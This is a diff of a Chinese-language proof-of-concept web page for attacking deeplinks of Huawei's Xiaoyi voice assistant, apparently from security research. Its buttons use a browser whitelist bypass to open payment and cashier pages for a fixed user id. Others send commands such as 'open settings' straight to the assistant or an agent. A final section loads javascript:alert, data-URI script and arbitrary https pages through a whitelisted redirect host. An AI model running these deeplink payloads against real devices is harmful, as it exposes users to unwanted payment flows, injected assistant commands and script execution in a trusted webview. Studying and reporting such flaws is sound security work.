@@ -3,57 +3,87 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>小艺 vassistant:// deeplink 支付页验证</title>
+<title>小艺 deeplink 白名单绕过验证（支付/指令/Web注入）</title>
 <style>
   body { font-family: -apple-system, "HarmonyOS Sans", "Segoe UI", sans-serif; background:#f5f6fa; margin:0; padding:16px; }
   .card { background:#fff; border-radius:12px; padding:16px; margin-bottom:14px; box-shadow:0 1px 4px rgba(0,0,0,.08); }
   h1 { font-size:18px; margin:0 0 4px; }
+  h2 { font-size:15px; margin:0 0 8px; color:#333; border-left:4px solid #f56c2d; padding-left:8px; }
   .sub { font-size:12px; color:#888; margin-bottom:12px; }
-  .btn { display:block; width:100%; padding:14px 0; margin:8px 0; border:none; border-radius:10px;
-         font-size:15px; font-weight:600; color:#fff; cursor:pointer; }
+  .btn { display:block; width:100%; padding:13px 0; margin:8px 0; border:none; border-radius:10px;
+         font-size:14px; font-weight:600; color:#fff; cursor:pointer; }
   .btn:active { opacity:.85; }
   .b1 { background:#f56c2d; } .b2 { background:#e60000; } .b3 { background:#8a2be2; }
   .b4 { background:#0066cc; } .b5 { background:#00a854; } .b6 { background:#666; }
+  .b7 { background:#c71585; } .b8 { background:#2e8b57; } .b9 { background:#8b0000; }
+  .b10 { background:#1e90ff; }
   .log { background:#111; color:#0f0; font-size:12px; padding:10px; border-radius:8px; min-height:80px; white-space:pre-wrap; word-break:break-all; }
   .uid-box { display:flex; gap:8px; margin:10px 0; }
   .uid-box input { flex:1; padding:10px; border:1px solid #ccc; border-radius:8px; font-size:14px; }
   .uid-box button { padding:10px 14px; border:none; border-radius:8px; background:#333; color:#fff; cursor:pointer; }
   .warn { background:#fff7e6; border:1px solid #ffd591; color:#ad6800; padding:10px; border-radius:8px; font-size:12px; margin-top:10px; }
+  .code { background:#f0f0f0; border-radius:6px; padding:8px; font-size:11px; word-break:break-all; margin:6px 0; }
 </style>
 </head>
 <body>
 
 <div class="card">
-  <h1>小艺 vassistant:// deeplink 支付页验证（浏览器拉起）</h1>
-  <div class="sub">验证假设：浏览器（com.huawei.hmos.browser）在 UNINSTALLED_BUNDLE_NAME_WHITE_LIST 白名单内 → isFromWhiteList=true → 绕过 shareOrPush 清 flags 门禁 → 拉起收银台</div>
+  <h1>小艺 deeplink 白名单绕过验证</h1>
+  <div class="sub">假设：浏览器（com.huawei.hmos.browser）在 UNINSTALLED_BUNDLE_NAME_WHITE_LIST 白名单（AppConstants.ts:1877）→ isFromWhiteList=true → 绕过 shareOrPush 清 flags / 指令 / Web 白名单门禁。在 <b>鸿蒙真机浏览器</b> 打开本页验证。</div>
 
   <div class="uid-box">
     <input id="uid" type="text" value="10086000911002479" placeholder="uid">
     <button onclick="saveUid()">应用 uid</button>
   </div>
+</div>
 
+<!-- ============ 一、支付页 ============ -->
+<div class="card">
+  <h2>一、支付页 / 会员页拉起（已实机确认）</h2>
   <button class="btn b1" onclick="openUrl('cashier')">① 收银台 cashierpage（from=shareH5）</button>
   <button class="btn b2" onclick="openUrl('cashier-push')">② 收银台 cashierpage（from=pushH5）</button>
   <button class="btn b3" onclick="openUrl('aipurchase')">③ 购买页 aipurchasepage（from=shareH5）</button>
   <button class="btn b4" onclick="openUrl('aipoints')">④ 积分页 aipointspage（from=shareH5）</button>
   <button class="btn b5" onclick="openUrl('cashier-agent')">⑤ 收银台 + agentId=1（对照）</button>
   <button class="btn b6" onclick="openUrl('main')">⑥ 仅主对话（from=shareH5，对照）</button>
+</div>
 
-  <div class="warn">
-    说明：① 需在 <b>HarmonyOS 真机浏览器</b> 打开本页；② 点按钮后若拉起小艺收银台/支付页 = 假设成立（浏览器白名单绕过）；
-    若只跳主对话 = 假设不成立或 scheme 未放行。③ 同时用 <code>hdc hilog | grep -E "isRequestInWhiteList|setBillingFlagsAndSuperlink|untrusted caller|openBillingSheetFromFlags|uid not same"</code> 抓日志。
-  </div>
+<!-- ============ 二、指令执行 ============ -->
+<div class="card">
+  <h2>二、指令执行（text / cmdText）</h2>
+  <div class="sub">text 走 HAG 云侧指令词校验（deeplinkCommandWordCheck）；cmdText 仅填输入框。验证两条链路实际表现。</div>
+  <button class="btn b7" onclick="openUrl('text-cmd')">⑦ text=“打开设置”指令（HAG 校验链路）</button>
+  <button class="btn b8" onclick="openUrl('text-agent')">⑧ text + agentId（发往指定 agent）</button>
+  <button class="btn b9" onclick="openUrl('cmdtext')">⑨ cmdText=“打开设置”（填输入框链路）</button>
+  <button class="btn b10" onclick="openUrl('startup')">⑩ startupAgent（JSON，拉起 agent + 直发 text）</button>
+  <div class="warn">观察：⑦/⑧ 若 HAG 校验通过会 startRecognizeWithText（hilog 抓 startRecognizeWithText/deeplinkCommandWordCheck/checkResult）；⑨ 应只填输入框不发送；⑩ 若 startWant 白名单通过可能直发 text。</div>
+</div>
+
+<!-- ============ 三、白名单域名参数注入 ============ -->
+<div class="card">
+  <h2>三、白名单域名参数注入（Web 加载）</h2>
+  <div class="sub">h5hosting-drcn.dbankcdn.cn 在 webview_whitelist_extension（string_array.json:33），isInWhiteList 仅匹配 host（WebviewWhiteListUtil.ets:26-32）→ 整条 URL 放行 → 页面内按 url 参数执行。验证跳转/JavaScript 执行是否落地。</div>
+  <button class="btn b1" onclick="openWeb('baidu')">⑪ 白名单域 openH5Page→https://www.baidu.com（跳转）</button>
+  <button class="btn b2" onclick="openWeb('javascript')">⑫ 白名单域 openH5Page→javascript:alert(1)（XSS）</button>
+  <button class="btn b3" onclick="openWeb('data')">⑬ 白名单域 openH5Page→data:text/html,...（任意 HTML）</button>
+  <button class="btn b4" onclick="openWeb('evil-https')">⑭ 白名单域 openH5Page→https://evil.example.com（任意 https）</button>
+  <div class="code" id="weburl"></div>
+  <div class="warn">⑪ 若 ExternalWebPage 实际加载并跳转百度 = 白名单域参数注入成立；⑫ 若弹出 alert(1) = javascript: 协议被执行（XSS 坐实）；⑬ 任意 HTML 加载 = 等价任意内容注入；⑭ 若加载恶意 https = 白名单被完全绕过（仅 host 校验缺陷）。</div>
 </div>
 
 <div class="card">
   <div class="sub">执行日志</div>
-  <div id="log" class="log">[就绪] 点击上方按钮触发 vassistant:// deeplink...</div>
+  <div id="log" class="log">[就绪] 点击上方按钮触发验证...</div>
 </div>
 
 <script>
   const UID_KEY = 'poc_billing_uid';
   const uidInput = document.getElementById('uid');
   const logEl = document.getElementById('log');
+  const webUrlEl = document.getElementById('weburl');
+
+  /** 白名单域名上的参数可控跳转页（host 在白名单 webview_whitelist_extension） */
+  const H5_DEEPLINK_BASE = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html?type=openH5Page&url=';
 
   function saveUid() { localStorage.setItem(UID_KEY, uidInput.value.trim()); log('uid 已保存: ' + uidInput.value.trim()); }
   function getUid() { return uidInput.value.trim() || localStorage.getItem(UID_KEY) || '10086000911002479'; }
@@ -61,7 +91,7 @@
   function log(msg) {
     const ts = new Date().toLocaleTimeString();
     logEl.textContent = `[${ts}] ${msg}\n` + logEl.textContent;
-    if (logEl.textContent.length > 4000) logEl.textContent = logEl.textContent.slice(0, 4000);
+    if (logEl.textContent.length > 5000) logEl.textContent = logEl.textContent.slice(0, 5000);
   }
 
   function openUrl(scene) {
@@ -69,36 +99,44 @@
     const base = 'vassistant://voice/main?';
     let uri = '';
     switch (scene) {
-      case 'cashier':
-        uri = `${base}from=shareH5&startmode=cashierpage&uid=${uid}`;
+      case 'cashier':        uri = `${base}from=shareH5&startmode=cashierpage&uid=${uid}`; break;
+      case 'cashier-push':   uri = `${base}from=pushH5&startmode=cashierpage&uid=${uid}`; break;
+      case 'aipurchase':     uri = `${base}from=shareH5&startmode=aipurchasepage&uid=${uid}`; break;
+      case 'aipoints':       uri = `${base}from=shareH5&startmode=aipointspage&uid=${uid}`; break;
+      case 'cashier-agent':  uri = `${base}from=shareH5&startmode=cashierpage&uid=${uid}&agentId=1`; break;
+      case 'main':           uri = `${base}from=shareH5&text=hello`; break;
+      // 指令执行
+      case 'text-cmd':       uri = `${base}from=shareH5&text=${encodeURIComponent('打开设置')}`; break;
+      case 'text-agent':     uri = `${base}from=shareH5&text=${encodeURIComponent('打开设置')}&agentId=1`; break;
+      case 'cmdtext':        uri = `${base}from=shareH5&cmdText=${encodeURIComponent('打开设置')}`; break;
+      case 'startup': {
+        const payload = { agentId: '1', text: '打开设置', agentName: '小艺' };
+        uri = `${base}from=shareH5&startupAgent=${encodeURIComponent(JSON.stringify(payload))}`;
         break;
-      case 'cashier-push':
-        uri = `${base}from=pushH5&startmode=cashierpage&uid=${uid}`;
-        break;
-      case 'aipurchase':
-        uri = `${base}from=shareH5&startmode=aipurchasepage&uid=${uid}`;
-        break;
-      case 'aipoints':
-        uri = `${base}from=shareH5&startmode=aipointspage&uid=${uid}`;
-        break;
-      case 'cashier-agent':
-        uri = `${base}from=shareH5&startmode=cashierpage&uid=${uid}&agentId=1`;
-        break;
-      case 'main':
-        uri = `${base}from=shareH5&text=hello`;
-        break;
+      }
     }
     log('触发: ' + uri);
-    // 浏览器拉起自定义 scheme：location.href 触发系统路由
-    try {
-      window.location.href = uri;
-      log('已发起跳转，等待系统拉起小艺...');
-    } catch (e) {
-      log('跳转异常: ' + e.message);
-    }
+    try { window.location.href = uri; log('已发起跳转，等待系统拉起小艺...'); }
+    catch (e) { log('跳转异常: ' + e.message); }
   }
 
-  // 初始 uid 从本地存储恢复
+  /** 白名单域名参数注入：先走 vassistant deeplink 打开 ExternalWebPage，再让其加载白名单域 URL */
+  function openWeb(scene) {
+    let target = '';
+    switch (scene) {
+      case 'baidu':      target = 'https://www.baidu.com'; break;
+      case 'javascript': target = 'javascript:alert(1)'; break;
+      case 'data':       target = 'data:text/html,<h1>POC-XSS-CLOUDXLAB</h1><script>alert(2)<\/script>'; break;
+      case 'evil-https': target = 'https://evil.example.com/poc'; break;
+    }
+    // ① 直接经 vassistant:// EXTERNAL_WEB_PAGE 加载白名单域 URL
+    const direct = `vassistant://voice/main?from=shareH5&page=pages/ExternalWebPage&url=${encodeURIComponent(H5_DEEPLINK_BASE + encodeURIComponent(target))}`;
+    webUrlEl.textContent = '目标 URL: ' + H5_DEEPLINK_BASE + encodeURIComponent(target);
+    log('触发 Web 注入: ' + H5_DEEPLINK_BASE + encodeURIComponent(target));
+    try { window.location.href = direct; log('已发起跳转（ExternalWebPage 加载白名单域页面）...'); }
+    catch (e) { log('跳转异常: ' + e.message); }
+  }
+
   const saved = localStorage.getItem(UID_KEY);
   if (saved) uidInput.value = saved;
 </script>
